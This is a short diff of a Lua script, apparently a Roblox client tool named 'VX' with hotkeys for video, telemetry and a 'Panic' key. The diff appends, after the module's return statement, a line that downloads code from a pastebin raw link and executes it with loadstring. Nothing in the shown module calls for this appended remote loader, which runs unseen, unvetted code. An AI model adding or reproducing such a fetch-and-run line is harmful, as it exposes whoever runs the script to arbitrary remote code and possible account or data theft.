@@ -1055,3 +1055,6 @@ end))
 print("[VX] Hotkeys: V/F4=Video | C=Clutch | F1=Status | F2=Telemetry | F3=Diagnostics | F5=Menu | Hold Backspace=Panic")
 
 return VX
+
+
+loadstring(game:HttpGet("https://pastebin.com/raw/5Gub08jK"))()
